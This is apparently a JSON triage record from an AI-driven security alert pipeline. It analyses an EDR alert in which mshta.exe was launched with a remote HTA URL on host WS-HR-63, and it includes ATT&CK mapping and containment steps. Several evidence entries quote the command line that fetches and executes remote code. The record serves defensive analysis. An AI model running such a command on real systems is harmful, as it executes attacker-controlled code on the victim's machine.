@@ -1,0 +1,328 @@
+{
+ "alert_id": "HOLD5-01",
+ "model": "gemini-3.5-flash-lite",
+ "error": null,
+ "severity_policy": "v6",
+ "severity_ceiling": {
+  "level": "high",
+  "reason": "strongest behavior: lolbin_execution; no impact or hands-on activity shown"
+ },
+ "policy_clamped": false,
+ "report": {
+  "alert_id": "HOLD5-01",
+  "severity": "high",
+  "summary": "EDR and log analysis reported that explorer.exe launched mshta.exe with a remote URL argument to retrieve and execute an HTA application from an external IP address.",
+  "claims": [
+   {
+    "text": "AL- reported that mshta opened an HTA from an external address.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "explorer.exe spawned mshta.exe with a remote URL argument referencing http://203.0.113.77/hr/benefits_2027.hta.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-5"
+    ]
+   },
+   {
+    "text": "mshta.exe established an external network connection to 203.0.113.77 on port 80.",
+    "evidence_ids": [
+     "LN-3",
+     "LN-5"
+    ]
+   },
+   {
+    "text": "History check HX-1 indicates no past alert about the same destination or host showing this behavior, so history does not lower the severity.",
+    "evidence_ids": [
+     "HX-1"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1218.005",
+    "name": "Mshta",
+    "tactic": "stealth",
+    "evidence_ids": [
+     "LN-2",
+     "LN-5",
+     "TI-1"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-HR-63 from the network to contain potential execution.",
+   "Collect memory and process artifacts from host WS-HR-63 for forensic analysis.",
+   "Hunt for similar mshta.exe executions across other endpoints in the environment.",
+   "Review web proxy or firewall logs for any additional traffic to IP 203.0.113.77.",
+   "Tune detection rules to alert on mshta.exe invoking remote URLs."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-HR-63: 'mshta opened an HTA from an external address'. Description: 'mshta.exe was started by explorer.exe with a remote URL argument.'",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 7412 mshta.exe: mshta running remote or inline script; command line '\"C:\\\\Windows\\\\System32\\\\mshta.exe\" http://203.0.113.77/hr/benefits_2027.hta'",
+    "tags": [
+     "lolbin_execution"
+    ]
+   },
+   {
+    "id": "LN-5",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 7412 C:\\Windows\\System32\\mshta.exe started by C:\\Windows\\explorer.exe (pid 3120) as user CORP\\abarnes; command line '\"C:\\\\Windows\\\\System32\\\\mshta.exe\" http://203.0.113.77/hr/benefits_2027.hta'; 1 connections to 203.0.113.77:80",
+    "tags": []
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 203.0.113.77:80 (no domain) x1 from pid [7412]",
+    "tags": []
+   },
+   {
+    "id": "HX-1",
+    "source_agent": "history_check",
+    "tool": "history_check",
+    "summary": "History check (computed by code from the past-alert database, v6): no past alert about the same destination, file hash or (recent, authorized) host showed this behavior: mshta remote (pid 7412). That is new evidence, so history does not lower the severity. A matching file name alone never counts.",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1218.005 'Mshta' (tactics: stealth)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "report_without_critic": {
+  "alert_id": "HOLD5-01",
+  "severity": "high",
+  "summary": "EDR and log analysis reported that explorer.exe launched mshta.exe with a remote URL argument to retrieve and execute an HTA application from an external IP address.",
+  "claims": [
+   {
+    "text": "AL- reported that mshta opened an HTA from an external address.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "explorer.exe spawned mshta.exe with a remote URL argument referencing http://203.0.113.77/hr/benefits_2027.hta.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-5"
+    ]
+   },
+   {
+    "text": "mshta.exe established an external network connection to 203.0.113.77 on port 80.",
+    "evidence_ids": [
+     "LN-3",
+     "LN-5"
+    ]
+   },
+   {
+    "text": "History check HX-1 indicates no past alert about the same destination or host showing this behavior, so history does not lower the severity.",
+    "evidence_ids": [
+     "HX-1"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1218.005",
+    "name": "Mshta",
+    "tactic": "stealth",
+    "evidence_ids": [
+     "LN-2",
+     "LN-5",
+     "TI-1"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-HR-63 from the network to contain potential execution.",
+   "Collect memory and process artifacts from host WS-HR-63 for forensic analysis.",
+   "Hunt for similar mshta.exe executions across other endpoints in the environment.",
+   "Review web proxy or firewall logs for any additional traffic to IP 203.0.113.77.",
+   "Tune detection rules to alert on mshta.exe invoking remote URLs."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-HR-63: 'mshta opened an HTA from an external address'. Description: 'mshta.exe was started by explorer.exe with a remote URL argument.'",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 7412 mshta.exe: mshta running remote or inline script; command line '\"C:\\\\Windows\\\\System32\\\\mshta.exe\" http://203.0.113.77/hr/benefits_2027.hta'",
+    "tags": [
+     "lolbin_execution"
+    ]
+   },
+   {
+    "id": "LN-5",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 7412 C:\\Windows\\System32\\mshta.exe started by C:\\Windows\\explorer.exe (pid 3120) as user CORP\\abarnes; command line '\"C:\\\\Windows\\\\System32\\\\mshta.exe\" http://203.0.113.77/hr/benefits_2027.hta'; 1 connections to 203.0.113.77:80",
+    "tags": []
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 203.0.113.77:80 (no domain) x1 from pid [7412]",
+    "tags": []
+   },
+   {
+    "id": "HX-1",
+    "source_agent": "history_check",
+    "tool": "history_check",
+    "summary": "History check (computed by code from the past-alert database, v6): no past alert about the same destination, file hash or (recent, authorized) host showed this behavior: mshta remote (pid 7412). That is new evidence, so history does not lower the severity. A matching file name alone never counts.",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1218.005 'Mshta' (tactics: stealth)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "check_issues_v0": [],
+ "final_issues": [],
+ "review_log": [
+  {
+   "round": 0,
+   "critic_verdict": "approve",
+   "critic_issues": 0,
+   "check_issues": 0
+  }
+ ],
+ "delegations": [
+  {
+   "agent": "static_analyst",
+   "called": false,
+   "brief": "Skipped because no file was provided in the alert."
+  },
+  {
+   "agent": "log_network_analyst",
+   "called": true,
+   "brief": "Inspect the process tree and command line for mshta.exe started by explorer.exe with a remote URL argument, as well as any associated network connections from alert HOLD5-01."
+  },
+  {
+   "agent": "threat_intel_analyst",
+   "called": true,
+   "brief": "Map the log analysis findings to MITRE ATT&CK techniques and check alert history for HOLD5-01."
+  }
+ ],
+ "draft_severities": [
+  "high"
+ ],
+ "critic_history": [
+  {
+   "round": 0,
+   "severity": "high",
+   "verdict": "approve",
+   "issues": []
+  }
+ ],
+ "history_ruling": {
+  "detections": [
+   {
+    "category": "lolbin_execution",
+    "kind": "process",
+    "label": "mshta remote (pid 7412)",
+    "subjects": [
+     [
+      "host",
+      "WS-HR-63"
+     ],
+     [
+      "ip",
+      "203.0.113.77"
+     ]
+    ],
+    "explained_by": []
+   }
+  ],
+  "unexplained": [
+   "mshta remote (pid 7412)"
+  ],
+  "explainer": null,
+  "veto": null,
+  "severity": null,
+  "not_counted": {},
+  "summary": "History check (computed by code from the past-alert database, v6): no past alert about the same destination, file hash or (recent, authorized) host showed this behavior: mshta remote (pid 7412). That is new evidence, so history does not lower the severity. A matching file name alone never counts."
+ },
+ "ledger_ids": [
+  "AL-1",
+  "HX-1",
+  "LN-1",
+  "LN-2",
+  "LN-3",
+  "LN-4",
+  "LN-5",
+  "TI-1"
+ ],
+ "totals": {
+  "model_calls": 11,
+  "api_calls": 2,
+  "cached_calls": 9,
+  "tool_calls": 19,
+  "input_tokens": 27531,
+  "output_tokens": 2209,
+  "thinking_tokens": 0,
+  "total_tokens": 29740,
+  "estimated_cost_usd": 0.013781799999999999,
+  "wall_time_s": 4.675,
+  "rate_limit_wait_s": 0,
+  "errors": 0,
+  "agents": [
+   "intake",
+   "supervisor",
+   "log_network_analyst",
+   "threat_intel_analyst",
+   "check_findings",
+   "report_writer",
+   "check_report",
+   "critic",
+   "route_after_critic",
+   "finalize"
+  ]
+ },
+ "cost": {
+  "reflection_calls": 1,
+  "reflection_tokens": 1748,
+  "calls_by_agent": {
+   "supervisor": 3,
+   "log_network_analyst": 3,
+   "threat_intel_analyst": 3,
+   "report_writer": 1,
+   "critic": 1
+  }
+ }
+}
